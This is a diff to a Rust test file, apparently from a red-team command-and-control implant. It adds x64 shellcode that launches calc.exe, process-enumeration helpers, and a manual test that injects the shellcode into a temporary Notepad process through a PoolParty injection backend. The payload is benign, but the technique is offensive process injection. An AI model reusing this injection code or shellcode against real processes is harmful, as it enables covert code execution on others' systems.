@@ -6,6 +6,8 @@ use super::flatten_chunks;
 use red_cell_common::demon::{DemonCommand, DemonInjectError, DemonInjectWay, DemonPackage};
 
 use super::super::dispatch;
+#[cfg(windows)]
+use super::super::inject::poolparty_inject_shellcode;
 use super::super::inject::{
     handle_inject_dll, handle_inject_shellcode, handle_proc_ppid_spoof, handle_spawn_dll,
     inject_status_response,
@@ -14,6 +16,63 @@ use crate::config::SpecterConfig;
 use crate::download::DownloadTracker;
 use crate::job::JobStore;
 use crate::token::TokenVault;
+
+/// Upstream poolparty-oxide example shellcode (starts `calc.exe`), used only
+/// by the ignored manual integration test below.
+#[cfg(windows)]
+const POOLPARTY_SAMPLE_SHELLCODE: &[u8] = &[
+    0x50, 0x51, 0x52, 0x53, 0x56, 0x57, 0x55, 0x6A, 0x60, 0x5A, 0x68, 0x63, 0x61, 0x6C, 0x63, 0x54,
+    0x59, 0x48, 0x83, 0xEC, 0x28, 0x65, 0x48, 0x8B, 0x32, 0x48, 0x8B, 0x76, 0x18, 0x48, 0x8B, 0x76,
+    0x10, 0x48, 0xAD, 0x48, 0x8B, 0x30, 0x48, 0x8B, 0x7E, 0x30, 0x03, 0x57, 0x3C, 0x8B, 0x5C, 0x17,
+    0x28, 0x8B, 0x74, 0x1F, 0x20, 0x48, 0x01, 0xFE, 0x8B, 0x54, 0x1F, 0x24, 0x0F, 0xB7, 0x2C, 0x17,
+    0x8D, 0x52, 0x02, 0xAD, 0x81, 0x3C, 0x07, 0x57, 0x69, 0x6E, 0x45, 0x75, 0xEF, 0x8B, 0x74, 0x1F,
+    0x1C, 0x48, 0x01, 0xFE, 0x8B, 0x34, 0xAE, 0x48, 0x01, 0xF7, 0x6A, 0x01, 0x5A, 0xFF, 0xD7, 0x48,
+    0x83, 0xC4, 0x30, 0x5D, 0x5F, 0x5E, 0x5B, 0x5A, 0x59, 0x58, 0xC3,
+];
+
+#[cfg(windows)]
+#[allow(unsafe_code)]
+fn process_ids_by_name(name: &str) -> Vec<u32> {
+    use windows_sys::Win32::Foundation::{CloseHandle, INVALID_HANDLE_VALUE};
+    use windows_sys::Win32::System::Diagnostics::ToolHelp::{
+        CreateToolhelp32Snapshot, PROCESSENTRY32W, Process32FirstW, Process32NextW,
+        TH32CS_SNAPPROCESS,
+    };
+
+    let snapshot = unsafe { CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0) };
+    if snapshot == INVALID_HANDLE_VALUE || snapshot.is_null() {
+        return Vec::new();
+    }
+    let mut entry: PROCESSENTRY32W = unsafe { std::mem::zeroed() };
+    entry.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+    let mut ids = Vec::new();
+    let mut ok = unsafe { Process32FirstW(snapshot, &mut entry) } != 0;
+    while ok {
+        let len = entry.szExeFile.iter().position(|&ch| ch == 0).unwrap_or(entry.szExeFile.len());
+        let exe = String::from_utf16_lossy(&entry.szExeFile[..len]);
+        if exe.eq_ignore_ascii_case(name) {
+            ids.push(entry.th32ProcessID);
+        }
+        ok = unsafe { Process32NextW(snapshot, &mut entry) } != 0;
+    }
+    unsafe { CloseHandle(snapshot) };
+    ids
+}
+
+#[cfg(windows)]
+#[allow(unsafe_code)]
+fn terminate_pid(pid: u32) {
+    use windows_sys::Win32::Foundation::CloseHandle;
+    use windows_sys::Win32::System::Threading::{OpenProcess, PROCESS_TERMINATE, TerminateProcess};
+
+    let handle = unsafe { OpenProcess(PROCESS_TERMINATE, 0, pid) };
+    if !handle.is_null() {
+        unsafe {
+            TerminateProcess(handle, 1);
+            CloseHandle(handle);
+        }
+    }
+}
 
 // ── Process injection tests ─────────────────────────────────────────────
 
@@ -185,6 +244,50 @@ fn poolparty_backend_invalid_target_falls_back_to_classic_bof() {
     assert_eq!(resp.payload.len(), 4);
     let status = u32::from_le_bytes(resp.payload[..4].try_into().unwrap());
     assert_eq!(status, u32::from(DemonInjectError::InvalidParam));
+}
+
+/// 手动集成：Agent 生产使用的 `poolparty_inject_shellcode` 对临时 Notepad 注入
+/// 上游示例 shellcode，期望出现新的 calc.exe。`#[ignore]` 避免常规测试弹出进程。
+#[cfg(windows)]
+#[test]
+#[ignore = "manual integration: spawns Notepad and launches calc via PoolParty"]
+fn poolparty_agent_end_to_end_injects_temp_notepad() {
+    let before_calc = process_ids_by_name("calc.exe");
+    let mut notepad = std::process::Command::new("notepad.exe").spawn().expect("spawn notepad.exe");
+    std::thread::sleep(std::time::Duration::from_millis(1500));
+    assert!(notepad.try_wait().expect("poll notepad").is_none(), "notepad exited early");
+    let target_pid = notepad.id();
+    let payload =
+        inject_shellcode_inject_payload(0, 1, POOLPARTY_SAMPLE_SHELLCODE, &[], target_pid);
+
+    let injection = poolparty_inject_shellcode(&payload);
+    let mut new_calc = Vec::new();
+    if injection.is_ok() {
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(8);
+        while std::time::Instant::now() < deadline {
+            new_calc = process_ids_by_name("calc.exe")
+                .into_iter()
+                .filter(|pid| !before_calc.contains(pid))
+                .collect();
+            if !new_calc.is_empty() {
+                break;
+            }
+            std::thread::sleep(std::time::Duration::from_millis(200));
+        }
+    }
+
+    let _ = notepad.kill();
+    let _ = notepad.wait();
+    for pid in &new_calc {
+        terminate_pid(*pid);
+    }
+
+    assert!(
+        injection.is_ok(),
+        "poolparty backend failed for temporary Notepad pid {target_pid}: {injection:?}"
+    );
+    assert_eq!(injection.unwrap(), DemonInjectError::Success);
+    assert!(!new_calc.is_empty(), "poolparty returned success but no calc.exe appeared");
 }
 
 #[test]
